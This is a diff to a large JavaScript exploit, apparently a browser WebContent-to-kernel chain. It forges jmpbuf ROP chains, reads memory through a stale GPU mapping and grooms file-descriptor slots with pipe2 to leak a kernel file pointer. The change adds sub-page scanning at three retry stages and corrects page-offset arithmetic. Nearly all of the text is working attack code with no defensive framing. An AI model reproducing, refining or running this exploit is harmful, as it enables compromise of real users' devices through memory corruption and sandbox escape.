@@ -3499,6 +3499,29 @@ return;
     let p12fdMaxFd = 0x83c;
     const p12fdPayCount = () => p12fdAll.reduce((n, s) => n + (s.pays > 0 ? 1 : 0), 0);
     if (p12fdPayCount() === 0) {
+      // Coarse scan only reads the first 4 KB of each 16 KB donor slot.
+      // When it finds nothing, scan the other three 4 KB sub-pages before
+      // giving up / growing the fd table. Keep one sample per slot so the
+      // candidate count and ROP-chain size do not grow.
+      for (let p12fdF0i = 0; p12fdF0i < 256; p12fdF0i++) {
+        if (p12fdAll[p12fdF0i].pays > 0) continue;
+        for (let p12fdF0s = 1; p12fdF0s < 4; p12fdF0s++) {
+          p12_setup_gpu_copy(p12fdPageVa(p12fdF0i) + p12fdF0s * 0x1000, 0x1000);
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait();
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const p12fdF0r = p12fdScan();
+          if (p12fdF0r.pays > 0 && p12fdF0r.sampleOff >= 0) {
+            p12fdF0r.sampleOff += p12fdF0s * 0x1000;
+            p12fdF0r.sample = '0x' + p12fdF0r.sampleQ0.toString(16) + '@0x' + p12fdF0r.sampleOff.toString(16);
+            p12fdAll[p12fdF0i] = p12fdF0r;
+            break;
+          }
+        }
+      }
+      try { logger.info('P12FD_FINE_SCAN|stage=0|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {}
+    }
+    if (p12fdPayCount() === 0) {
       probePre('p12fd-retry1-start');
       p12fdBuildDup(450, p12_shm_fd);
       forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
@@ -4817,6 +4840,29 @@ return;
     }
     if (p12fdRetryStage === 1) probePost('p12fd-retry1-scan', 'payPages=' + p12fdPayCount());
     if (p12fdRetryStage === 1) { try { logger.info('P12FD_RETRY1_SCAN|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {} }
+    if (p12fdRetryStage === 1 && p12fdPayCount() === 0) {
+      // Coarse scan only reads the first 4 KB of each 16 KB donor slot.
+      // When it finds nothing, scan the other three 4 KB sub-pages before
+      // giving up / growing the fd table. Keep one sample per slot so the
+      // candidate count and ROP-chain size do not grow.
+      for (let p12fdF1i = 0; p12fdF1i < 256; p12fdF1i++) {
+        if (p12fdAll[p12fdF1i].pays > 0) continue;
+        for (let p12fdF1s = 1; p12fdF1s < 4; p12fdF1s++) {
+          p12_setup_gpu_copy(p12fdPageVa(p12fdF1i) + p12fdF1s * 0x1000, 0x1000);
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait();
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const p12fdF1r = p12fdScan();
+          if (p12fdF1r.pays > 0 && p12fdF1r.sampleOff >= 0) {
+            p12fdF1r.sampleOff += p12fdF1s * 0x1000;
+            p12fdF1r.sample = '0x' + p12fdF1r.sampleQ0.toString(16) + '@0x' + p12fdF1r.sampleOff.toString(16);
+            p12fdAll[p12fdF1i] = p12fdF1r;
+            break;
+          }
+        }
+      }
+      try { logger.info('P12FD_FINE_SCAN|stage=1|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {}
+    }
     if (p12fdRetryStage === 1 && p12fdPayCount() === 0) {
       probePre('p12fd-retry2-start');
       p12fdBuildDup(450, p12_shm_fd);
@@ -6156,6 +6202,29 @@ return;
     }
     if (p12fdRetryStage === 2) probePost('p12fd-retry2-scan', 'payPages=' + p12fdPayCount());
     if (p12fdRetryStage === 2) { try { logger.info('P12FD_RETRY2_SCAN|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {} }
+    if (p12fdRetryStage === 2 && p12fdPayCount() === 0) {
+      // Coarse scan only reads the first 4 KB of each 16 KB donor slot.
+      // When it finds nothing, scan the other three 4 KB sub-pages before
+      // giving up / growing the fd table. Keep one sample per slot so the
+      // candidate count and ROP-chain size do not grow.
+      for (let p12fdF2i = 0; p12fdF2i < 256; p12fdF2i++) {
+        if (p12fdAll[p12fdF2i].pays > 0) continue;
+        for (let p12fdF2s = 1; p12fdF2s < 4; p12fdF2s++) {
+          p12_setup_gpu_copy(p12fdPageVa(p12fdF2i) + p12fdF2s * 0x1000, 0x1000);
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait();
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const p12fdF2r = p12fdScan();
+          if (p12fdF2r.pays > 0 && p12fdF2r.sampleOff >= 0) {
+            p12fdF2r.sampleOff += p12fdF2s * 0x1000;
+            p12fdF2r.sample = '0x' + p12fdF2r.sampleQ0.toString(16) + '@0x' + p12fdF2r.sampleOff.toString(16);
+            p12fdAll[p12fdF2i] = p12fdF2r;
+            break;
+          }
+        }
+      }
+      try { logger.info('P12FD_FINE_SCAN|stage=2|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {}
+    }
     if (p12fdRetryStage > 0) {
       p12WaitNs = 100000000;
       p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -6486,10 +6555,11 @@ const p12fdRecon = (rawLo, raw3) => {
 // Stage 1: free an adjacent active-page fd slot, then pipe2 so its second
 // fd lands exactly in that slot (dup2 and F_DUPFD are blocked in WebContent).
 const p12fdPipeFdsOff = p12_map_off + 0x2400;
-let p12fdTgtOff = p12fdActive.s.sampleOff + 0x30;
+const p12fdActiveOff = p12fdActive.s.sampleOff & 0xfff;
+let p12fdTgtOff = p12fdActiveOff + 0x30;
 let p12fdTgtFd = p12fdHitFd + 1;
 if (p12fdTgtOff + 0x18 > 0x1000) {
-  p12fdTgtOff = p12fdActive.s.sampleOff - 0x30;
+  p12fdTgtOff = p12fdActiveOff - 0x30;
   p12fdTgtFd = p12fdHitFd - 1;
 }
 if (p12fdTgtOff < 0 || p12fdTgtFd < 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_TGTFAIL', 'fail'); return; }
@@ -6534,7 +6604,7 @@ const p12fdOwnL = stage_view.getUint32(RESULT_OFF, true), p12fdOwnH = stage_view
 probePost('p12fd-sigio-set', `pid=0x${hex32(p12fdPid)}|sigFd=${p12fdSigFd}|ioctl_fiosetown=0x${hex32(p12fdOwnH)}${hex32(p12fdOwnL)}`);
 if (p12fdOwnL !== 0 || p12fdOwnH !== 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_SIGIO_FAIL|ioctl', 'fail'); return; }
 // Stage 2: GPU-read the active page from the stale mapping to obtain the pipe struct file*.
-p12_setup_gpu_copy(p12fdPageVa(p12fdActive.i), 0x1000);
+p12_setup_gpu_copy(p12fdPageVa(p12fdActive.i) + (p12fdActive.s.sampleOff & ~0xfff), 0x1000);
 triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 const p12fdGpL = stage_view.getUint32(RESULT_OFF, true), p12fdGpH = stage_view.getUint32(RESULT_OFF + 4, true);
 p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
